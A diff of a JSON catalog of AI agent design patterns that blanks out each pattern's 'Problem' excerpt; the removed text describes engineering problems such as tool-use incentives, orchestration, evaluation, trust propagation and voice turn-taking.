-    "excerpt": "\n## Problem\nCoding agents often underutilize specialized tools (for example, compilers, linters, test runners) when left to optimize only for final task success. They default to \"thinking\" tokens—generating internal chain-of-thought—instead of invoking external tools, which can slow down development and lead to suboptimal code outputs.\n\n- Reasoning models trained in the R1 style are, as the source talk puts it, single-turn reasoners that are not yet general-purpose agents. In the reading of the author of this pattern, they reason in thinking tokens by default and do not reliably reach for tools unless the reward structure makes tool use pay off.\n- Without intermediate incentives, the agent has no incentive to write code, compile, or run tests until the very end.\n- Sparse final rewards provide insufficient signal for learning optimal tool-use patterns across multi-step episodes."
+    "excerpt": ""
   },
   {
     "title": "Tool Use Steering via Prompting",
@@ -7759,7 +7794,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-10",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI agents equipped with multiple tools (shell access, file system operations, web search, custom CLIs, several patching tools) need clear guidance on when, why, and how to use them. Simply having tools available does not guarantee they will be used appropriately, especially for tools unfamiliar to the base model or specific to a team's workflow. Common anti-patterns:\n\n- Using `Write` for a small change when `Edit` would preserve context and comments\n- Running `sed` or heredocs through `Bash` for file modification instead of a structured edit tool\n- Launching subagents for simple exploration, or exploring sequentially when parallel would be faster\n- Picking a generic text-replace tool for a refactor that needs an AST-aware one, breaking imports or references\n- Skipping build verification after code changes, so errors cascade\n- Tool selection varies between runs for the same task\n\nThese inefficiencies compound across long sessions, resulting in wasted tokens, slower completion, and more user corrections."
+    "excerpt": ""
   },
   {
     "title": "Tracker-as-Desired-State Reconciliation",
@@ -7815,7 +7850,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nAn orchestrator that dispatches long-running agents needs to answer two questions continuously: *what work exists*, and *is it still wanted*. Two common answers both fail in production.\n\n**Edge-triggered dispatch.** A webhook or event fires and an agent starts. If the delivery is lost — receiver redeploy, outage, rate limit, a paused queue — the work silently never happens. Nothing is wrong anywhere; there is simply no record that anything should have occurred. Replaying the event stream is not a fix, because a second `issue.assigned` delivery starts a second agent.\n\n**A private queue inside the orchestrator.** Now there are two systems of record. The board says `In Review`; the orchestrator's table says `running`. They drift, and the drift is invisible until someone asks why an agent is still burning tokens on a ticket that was closed yesterday. Worse, the human's natural control gesture — dragging a card — does nothing, so cancellation needs a second control surface that the team does not have open.\n\nBoth failures share a root cause: dispatch is derived from *events about* the work rather than from *the state of* the work. That also leaves crash recovery as bespoke resume logic, and leaves the audit trail in agent logs no one reads instead of on the ticket everyone reads."
+    "excerpt": ""
   },
   {
     "title": "Trajectory & State-Invariant Evaluation",
@@ -7868,7 +7903,7 @@
     "updated_at": "2026-11-25",
     "last_reviewed": "2026-12-11",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nA tool-using agent ends with a sentence such as \"I canceled order #42 and issued the refund\". A grader that reads that sentence cannot see what happened in the environment. Four outcomes share the same prose:\n\n- The agent did not make the API call.\n- The agent canceled the wrong order.\n- The agent canceled the correct order, but without the confirmation that the policy demands.\n- The agent succeeded in one run of five.\n\nThe two usual fixes also fail. Exact trajectory matching compares the tool calls with one reference run, and it fails each other valid path. [OSWorld](https://arxiv.org/abs/2404.07972) names this defect of earlier benchmarks: their \"non-execution-based evaluation assumes a single solution for each task and wrongfully penalizes alternative correct solutions\". One run hides the variance. [tau-bench](https://arxiv.org/abs/2406.12045) adds that \"the trajectory can be extremely diverse for the same task, and success criteria are multi-faceted\"."
+    "excerpt": ""
   },
   {
     "title": "Transitive Vouch-Chain Trust",
@@ -7910,7 +7945,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "unverified",
-    "excerpt": "\n## Problem\nWhen autonomous agents interact without a central authority, trust decisions are binary: either you trust an agent completely or you do not trust it at all. There is no mechanism to derive partial, evidence-based trust from indirect relationships.\n\nTraditional approaches fail in different ways:\n- **Central registries** create single points of failure and require all agents to trust the same authority.\n- **Self-asserted identity** (claiming \"I am X\") provides no verification — any agent can claim any identity.\n- **Binary web-of-trust** (PGP model) only answers \"is this key valid?\" but not \"how much should I trust this agent's competence or intent?\"\n\nAgents need a way to build trust networks where trust propagates through verified relationships, decays with distance, and remains auditable end-to-end."
+    "excerpt": ""
   },
   {
     "title": "Tree-of-Thought Reasoning",
@@ -7943,7 +7978,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nLinear reasoning commits early to one path and can fail silently when intermediate assumptions are wrong. On complex planning or synthesis tasks, this causes premature convergence, weak recovery from mistakes, and missed alternatives that a broader search would discover."
+    "excerpt": ""
   },
   {
     "title": "Unified Tool Gateway",
@@ -8006,7 +8041,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAs agent capabilities grow, they need access to an expanding set of external tools — web search, image generation, competitor research, security scanning, video production, and more. Each tool typically requires its own API key, authentication flow, rate-limiting logic, and billing integration.\n\nThis creates several compounding problems:\n\n* **Credential sprawl**: Agents or their operators must manage dozens of API keys across different providers, each with different authentication schemes.\n* **Integration tax**: Every new tool requires custom integration code — error handling, retries, schema translation, and response normalization.\n* **Billing fragmentation**: Usage is scattered across many provider dashboards, making cost tracking and budget enforcement difficult.\n* **Discovery overhead**: Agents have no unified way to find what tools are available or what capabilities they can access."
+    "excerpt": ""
   },
   {
     "title": "Variance-Based RL Sample Selection",
@@ -8042,7 +8077,7 @@
     "updated_at": "2026-12-14",
     "last_reviewed": "2026-12-14",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nNot all training samples are equally valuable for reinforcement learning. This pattern builds on **Prioritized Experience Replay** (Schaul et al., 2016), which introduced TD-error-based sample prioritization for value learning.\n\n- **Zero-variance samples**: the model gets the same score every time (always correct or always wrong), so there is no learning signal\n- **Wasted compute**: training on samples where the model has no uncertainty wastes expensive RL exploration\n- **Poor data utilization**: with limited training budgets, you want to maximize learning from each sample\n- **Unclear training potential**: it is hard to know if your dataset will support effective RL training\n\nBaseline evaluations that Theo ran on the FinQA benchmark found that about 85% of samples had zero variance (the model always got them right or always wrong), so only about 15% of the samples could actually contribute to learning."
+    "excerpt": ""
   },
   {
     "title": "Verbose Reasoning Transparency",
@@ -8084,7 +8119,7 @@
     "updated_at": "2026-12-10",
     "last_reviewed": "2026-12-10",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAI agents, especially those using complex models or multiple tools, can sometimes behave like \"black boxes.\" Users may not understand why an agent made a particular decision, chose a specific tool, or generated a certain output. This lack of transparency can hinder debugging, trust, and the ability to effectively guide the agent."
+    "excerpt": ""
   },
   {
     "title": "Verified Agent Egress",
@@ -8125,7 +8160,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAn agent can be tricked into making an outbound request that looks fine at the network layer but carries a false claim: a payment to the wrong recipient, an API call with tampered parameters, a tool call whose arguments do not match what the user approved. A domain allow-list or egress firewall lets the call through because the destination is allowed; it never checks whether the *content* of the request is truthful. In regulated or high-value flows, teams need each outbound call to prove it matches a trusted source of truth before it leaves, without exposing that source of truth to the agent or the destination."
+    "excerpt": ""
   },
   {
     "title": "Versioned Constitution Governance",
@@ -8163,7 +8198,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nWhen agents can modify policy/constitution text, safety regressions can be introduced gradually and go unnoticed. Without versioning, signatures, and policy review gates, teams cannot prove who changed what, why it changed, or whether critical safeguards were weakened."
+    "excerpt": ""
   },
   {
     "title": "Virtual Machine Operator Agent",
@@ -8204,7 +8239,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nAI agents need to perform complex tasks beyond simple code generation or text manipulation. They require the ability to interact with a full computer environment to execute code, manage system resources, install software, and operate various applications."
+    "excerpt": ""
   },
   {
     "title": "Visual AI Multimodal Integration",
@@ -8249,7 +8284,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nMany real-world tasks require understanding and processing visual information alongside text. Traditional text-only agents miss critical information present in images, videos, diagrams, and visual interfaces. This limitation prevents agents from helping with tasks like analyzing screenshots, debugging UI issues, understanding charts, processing security footage, or working with visual documentation."
+    "excerpt": ""
   },
   {
     "title": "Voice Agent Turn-Taking & Barge-In Handling",
@@ -8301,7 +8336,7 @@
     "updated_at": "2026-12-11",
     "last_reviewed": "2026-12-11",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nA chat loop gets turn-taking for free. The user submits a message, and the agent replies after that. Live audio has no submit event. From a sound stream, the agent must decide when the user has finished and when the user has cut in.\n\n[Chain-of-Thought Monitoring & Interruption](chain-of-thought-monitoring-interruption.md) gives the user a stop button for reasoning that the user can read. A voice channel has no button. The user speaks, and the agent must recognize that speech as a stop signal.\n\nThe common port of a chat loop to audio uses one voice activity detector (VAD) and a silence timer. It fails in three ways:\n\n- **It cuts users off.** A pause after \"I'd like to book...\" starts the reply, and the agent talks over the rest of the sentence.\n- **It stops for anything.** A cough, a door, or a listener's \"uh-huh\" counts as speech, so the agent stops in the middle of an answer.\n- **It answers words that nobody heard.** After the agent is cut off, its complete reply stays in the conversation history. The next reply assumes that the user heard all of it.\n\nA fourth defect appears when the agent calls a tool. Speech stops, the caller hears silence, and many callers start to speak again or hang up."
+    "excerpt": ""
   },
   {
     "title": "Workflow Evals with Mocked Tools",
@@ -8346,7 +8381,7 @@
     "updated_at": "2026-12-12",
     "last_reviewed": "2026-12-11",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nUnit tests, linters, and typecheckers validate individual components but do not test agent workflows end to end. It is easy to create prompts that do not work well although every underlying piece is correct. You need to validate that prompts and tools work together effectively as a system."
+    "excerpt": ""
   },
   {
     "title": "Working Memory via Task Tracking",
@@ -8386,7 +8421,7 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nDuring complex multi-step tasks, AI agents lose track of:\n- What tasks are pending, in progress, or completed\n- Which tasks are blocked by dependencies\n- Verification steps that need to run\n- Next actions after context switches\n\nThis leads to redundant work, forgotten tasks, and confused users."
+    "excerpt": ""
   },
   {
     "title": "Workspace-Native Multi-Agent Orchestration",
@@ -8425,7 +8460,7 @@
     "updated_at": "2026-12-15",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nMany teams struggle to run agentic workflows because their agent tooling is separate from their day-to-day collaboration environment. The result is fragmented context, brittle integrations, and high setup overhead.\n\nCommon pain points include:\n\n- Agents are difficult to create and version for non-engineering users.\n- Context, memory, and knowledge sources are spread across ad hoc systems.\n- Multi-agent workflows require custom glue for routing, event triggers, and state transfer.\n- Integrating agents with operational tools (issue trackers, docs, chat, CRM) is expensive."
+    "excerpt": ""
   },
   {
     "title": "Zero-Trust Agent Mesh",
@@ -8465,6 +8500,6 @@
     "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nIn multi-agent systems, trust boundaries are often implicit: agents communicate by convention without verifiable identity, and delegation chains are hard to audit. This enables impersonation, privilege confusion, and unverifiable task delegation."
+    "excerpt": ""
   }
 ]
